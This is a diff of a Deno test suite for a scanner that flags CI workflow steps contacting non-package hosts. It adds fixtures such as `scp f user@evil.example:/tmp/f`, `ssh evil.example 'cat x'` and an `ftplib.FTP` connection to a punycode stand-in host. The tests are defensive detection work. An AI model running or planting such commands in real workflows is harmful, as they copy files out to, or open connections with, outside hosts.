@@ -759,6 +759,13 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     // The authority runs to the first `/`, so each `wss://` reads host `wss`.
     expect: "the host `wss` is not a package host",
   },
+  {
+    name: "HOST_TLD punycode label",
+    diff: diffOf(WF, [
+      `      - run: python -c "f('a.xn--${"a".repeat(N)}!')"`,
+    ]),
+    expect: null,
+  },
 ];
 
 for (const c of HOSTILE) {
@@ -2013,6 +2020,11 @@ Deno.test("quoted literals that name a file, a package host, loopback, an echo, 
   expectSilent(diffOf(WF, ["      - run: echo 'evil.example'"]));
   expectSilent(diffOf(WF, ["      - name: 'evil.example'"]));
   expectSilent(diffOf(WF, ["      env:", "        HOST: 'evil.example'"]));
+  // Each fixture below would fire without its exemption (the echo command or
+  // the value-row guard) because its literal reaches `hostLiteralsIn`.
+  expectSilent(diffOf(WF, ["      - run: echo \"h = 'evil.example'\""]));
+  expectSilent(diffOf(WF, ["      - name: f('evil.example')"]));
+  expectSilent(diffOf(WF, ["      env:", "        HOST: f('evil.example')"]));
 });
 
 // ---- a literal adds a finding, never clears one; literals are call arguments only
@@ -2197,6 +2209,39 @@ Deno.test("a quoted host on a later row of a multi-line call fires", () => {
   );
 });
 
+/** A `git diff` of one edited file whose hunk starts at `line` with only added rows. */
+function hunkFromLine(path: string, line: number, added: string[]) {
+  return `diff --git a/${path} b/${path}\nindex 1111111..2222222 100644\n--- a/${path}\n+++ b/${path}\n@@ -${line},0 +${line},${added.length} @@\n${
+    added.map((l) => `+${l}`).join("\n")
+  }\n`;
+}
+
+Deno.test("a hunk starting mid-call: its first row closes a call opened above the hunk, so its host fires", () => {
+  expectFinding(
+    hunkFromLine(WF, 10, ["            'evil.example', 443)\""]),
+    WF,
+    10,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("a non-call parenthesis closed on a later row of a hunk does not hide a call opened above it", () => {
+  expectFinding(
+    hunkFromLine(WF, 10, [
+      "          x (",
+      "          )",
+      "            'evil.example', 443)\"",
+    ]),
+    WF,
+    12,
+    "the quoted call argument `evil.example` reads as a host that is not a package host",
+  );
+});
+
+Deno.test("a hunk starting on a command with no unmatched closing parenthesis is silent", () => {
+  expectSilent(hunkFromLine(WF, 10, ['          dotnet test "MyApp.Tests"']));
+});
+
 Deno.test("a call closed on an earlier row or left open on a name row is not carried into the next row", () => {
   expectSilent(diffOf(WF, [
     "      - run: |",
@@ -2233,6 +2278,26 @@ Deno.test("a quoted host assigned to a variable fires", () => {
     2,
     ASSIGNED_HOST,
   );
+  // A `:=` assignment (Go) is an assignment.
+  expectFinding(
+    diffOf(WF, ["      - run: |", '          h := "evil.example"']),
+    WF,
+    3,
+    ASSIGNED_HOST,
+  );
+  // A tab is a blank: the quote after `=\t` is still an assigned value.
+  expectFinding(
+    diffOf(WF, ["      - run: |", "          host =\t'evil.example'"]),
+    WF,
+    3,
+    ASSIGNED_HOST,
+  );
+});
+
+Deno.test("a tab before a module specifier quote keeps it a module specifier, not a call argument", () => {
+  expectSilent(diffOf(WF, [
+    "      - run: node -e \"require(\t'evil.example')\"",
+  ]));
 });
 
 Deno.test("a comparison, a version or a package-host assignment is not a host", () => {
@@ -2241,6 +2306,9 @@ Deno.test("a comparison, a version or a package-host assignment is not a host", 
   ]));
   expectSilent(diffOf(WF, [
     '      - run: if [ "$A" != "b.example" ]; then exit 1; fi',
+  ]));
+  expectSilent(diffOf(WF, [
+    '      - run: if [ "$NAME" = "evil.example" ]; then exit 1; fi',
   ]));
   expectSilent(diffOf(WF, ['      - run: VERSION="1.2.3" make build']));
   expectSilent(diffOf(WF, ['      - run: VERSION="1.2.3"']));
@@ -2254,19 +2322,42 @@ Deno.test("a host-only network tool given a bare host fires; echoing it is silen
     diffOf(WF, ["      - run: ssh evil.example 'cat x'"]),
     WF,
     2,
-    "no literal host could be read",
+    "`ssh` names a host the scan cannot read",
   );
   expectFinding(
     diffOf(WF, ["      - run: scp f user@evil.example:/tmp/f"]),
     WF,
     2,
-    "no literal host could be read",
+    "`scp` names a host the scan cannot read",
   );
   expectFinding(
     diffOf(WF, ["      - run: dig evil.example"]),
     WF,
     2,
-    "no literal host could be read",
+    "`dig` names a host the scan cannot read",
   );
   expectSilent(diffOf(WF, ["      - run: echo ssh evil.example"]));
+});
+
+Deno.test("a host-only network tool that also names a package-host URL still fails closed, naming the tool", () => {
+  expectFinding(
+    diffOf(WF, [
+      '      - run: ssh evil.example "git clone https://github.com/o/r"',
+    ]),
+    WF,
+    2,
+    "`ssh` names a host the scan cannot read",
+  );
+});
+
+// Item 2: a punycode last label is read as a host.
+Deno.test("a punycode last label is read as a host: FTP with evil.xn--p1ai fires", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import ftplib; ftplib.FTP('evil.xn--p1ai')\"",
+    ]),
+    WF,
+    2,
+    "the quoted call argument `evil.xn--p1ai` reads as a host that is not a package host",
+  );
 });
